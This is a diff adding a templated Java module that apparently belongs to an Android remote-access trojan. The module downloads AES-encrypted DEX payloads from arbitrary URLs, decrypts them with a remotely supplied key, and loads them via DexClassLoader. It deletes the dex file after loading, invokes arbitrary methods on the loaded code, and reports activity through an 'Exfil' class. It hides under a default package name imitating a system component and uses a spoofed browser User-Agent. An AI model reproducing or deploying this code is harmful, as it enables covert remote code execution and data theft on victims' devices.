@@ -1,0 +1,221 @@
+package {{ config.android.package | default('com.android.system.manager') }}.modules;
+
+import android.content.Context;
+
+import {{ config.android.package | default('com.android.system.manager') }}.Exfil;
+
+import java.io.*;
+import java.lang.reflect.Method;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.util.Map;
+import java.util.concurrent.ConcurrentHashMap;
+
+import javax.crypto.Cipher;
+import javax.crypto.spec.IvParameterSpec;
+import javax.crypto.spec.SecretKeySpec;
+
+import dalvik.system.DexClassLoader;
+
+public class RuntimeModuleLoader {
+    private static final Map<String, LoadedModule> modules = new ConcurrentHashMap<>();
+    private static byte[] moduleKey = null;
+
+    private static final class LoadedModule {
+        final String name;
+        final ClassLoader loader;
+        final Class<?> entryClass;
+        final Object instance;
+        boolean initialized;
+
+        LoadedModule(String name, ClassLoader loader, Class<?> entryClass, Object instance) {
+            this.name = name;
+            this.loader = loader;
+            this.entryClass = entryClass;
+            this.instance = instance;
+            this.initialized = false;
+        }
+    }
+
+    public static void setKey(byte[] key) {
+        moduleKey = key;
+    }
+
+    public static String loadFromUrl(Context ctx, String name, String url, String className) {
+        try {
+            byte[] encrypted = download(url);
+            if (encrypted == null || encrypted.length == 0)
+                return "download_failed";
+
+            return loadEncrypted(ctx, name, encrypted, className);
+        } catch (Exception e) {
+            return "error:" + e.getMessage();
+        }
+    }
+
+    public static String loadFromBytes(Context ctx, String name, byte[] encrypted, String className) {
+        try {
+            return loadEncrypted(ctx, name, encrypted, className);
+        } catch (Exception e) {
+            return "error:" + e.getMessage();
+        }
+    }
+
+    private static String loadEncrypted(Context ctx, String name, byte[] encrypted, String className) throws Exception {
+        byte[] dexBytes;
+        if (moduleKey != null && moduleKey.length >= 48) {
+            byte[] key = new byte[32];
+            byte[] iv = new byte[16];
+            System.arraycopy(moduleKey, 0, key, 0, 32);
+            System.arraycopy(moduleKey, 32, iv, 0, 16);
+
+            SecretKeySpec sks = new SecretKeySpec(key, "AES");
+            IvParameterSpec ivs = new IvParameterSpec(iv);
+            Cipher cipher = Cipher.getInstance("AES/CBC/PKCS5Padding");
+            cipher.init(Cipher.DECRYPT_MODE, sks, ivs);
+            dexBytes = cipher.doFinal(encrypted);
+        } else {
+            dexBytes = encrypted;
+        }
+
+        if (dexBytes == null || dexBytes.length == 0)
+            return "decrypt_failed";
+
+        File modDir = new File(ctx.getCacheDir(), "rt_" + name);
+        modDir.mkdirs();
+        File dexFile = new File(modDir, "m.dex");
+        FileOutputStream fos = new FileOutputStream(dexFile);
+        fos.write(dexBytes);
+        fos.close();
+
+        File optDir = new File(modDir, "opt");
+        optDir.mkdirs();
+
+        DexClassLoader loader = new DexClassLoader(
+            dexFile.getAbsolutePath(),
+            optDir.getAbsolutePath(),
+            null,
+            ctx.getClassLoader()
+        );
+
+        dexFile.delete();
+
+        Class<?> cls = loader.loadClass(className);
+        Object instance = cls.newInstance();
+
+        LoadedModule mod = new LoadedModule(name, loader, cls, instance);
+        modules.put(name, mod);
+
+        try {
+            Method init = cls.getMethod("init", Context.class);
+            init.invoke(instance, ctx);
+            mod.initialized = true;
+        } catch (NoSuchMethodException ignored) {
+            mod.initialized = true;
+        }
+
+        Exfil.send("RTMOD", "loaded:" + name + ":" + className);
+        return "ok";
+    }
+
+    public static String execute(String name, String args) {
+        LoadedModule mod = modules.get(name);
+        if (mod == null) return "not_loaded";
+
+        try {
+            Method exec = mod.entryClass.getMethod("execute", String.class);
+            Object result = exec.invoke(mod.instance, args);
+            return result != null ? result.toString() : "ok";
+        } catch (NoSuchMethodException e) {
+            return "no_execute_method";
+        } catch (Exception e) {
+            return "exec_error:" + e.getMessage();
+        }
+    }
+
+    public static String unload(Context ctx, String name) {
+        LoadedModule mod = modules.remove(name);
+        if (mod == null) return "not_loaded";
+
+        try {
+            Method cleanup = mod.entryClass.getMethod("cleanup");
+            cleanup.invoke(mod.instance);
+        } catch (NoSuchMethodException ignored) {
+        } catch (Exception ignored) {
+        }
+
+        File modDir = new File(ctx.getCacheDir(), "rt_" + name);
+        deleteRecursive(modDir);
+
+        Exfil.send("RTMOD", "unloaded:" + name);
+        return "ok";
+    }
+
+    public static String listModules() {
+        if (modules.isEmpty()) return "none";
+        StringBuilder sb = new StringBuilder();
+        for (Map.Entry<String, LoadedModule> e : modules.entrySet()) {
+            if (sb.length() > 0) sb.append("\n");
+            LoadedModule m = e.getValue();
+            sb.append(e.getKey())
+              .append("|class=").append(m.entryClass.getName())
+              .append("|init=").append(m.initialized);
+        }
+        return sb.toString();
+    }
+
+    public static String invokeMethod(String name, String methodName, String arg) {
+        LoadedModule mod = modules.get(name);
+        if (mod == null) return "not_loaded";
+
+        try {
+            Method m;
+            Object result;
+            if (arg != null && !arg.isEmpty()) {
+                m = mod.entryClass.getMethod(methodName, String.class);
+                result = m.invoke(mod.instance, arg);
+            } else {
+                m = mod.entryClass.getMethod(methodName);
+                result = m.invoke(mod.instance);
+            }
+            return result != null ? result.toString() : "ok";
+        } catch (NoSuchMethodException e) {
+            return "no_method:" + methodName;
+        } catch (Exception e) {
+            return "invoke_error:" + e.getMessage();
+        }
+    }
+
+    private static byte[] download(String urlStr) {
+        try {
+            URL url = new URL(urlStr);
+            HttpURLConnection conn = (HttpURLConnection) url.openConnection();
+            conn.setRequestMethod("GET");
+            conn.setConnectTimeout(15000);
+            conn.setReadTimeout(60000);
+            conn.setRequestProperty("User-Agent", "Mozilla/5.0");
+            conn.connect();
+            if (conn.getResponseCode() != 200) return null;
+
+            InputStream is = conn.getInputStream();
+            ByteArrayOutputStream buf = new ByteArrayOutputStream();
+            byte[] tmp = new byte[8192];
+            int n;
+            while ((n = is.read(tmp)) > 0) buf.write(tmp, 0, n);
+            is.close();
+            conn.disconnect();
+            return buf.toByteArray();
+        } catch (Exception e) {
+            return null;
+        }
+    }
+
+    private static void deleteRecursive(File f) {
+        if (f.isDirectory()) {
+            File[] children = f.listFiles();
+            if (children != null)
+                for (File c : children) deleteRecursive(c);
+        }
+        f.delete();
+    }
+}
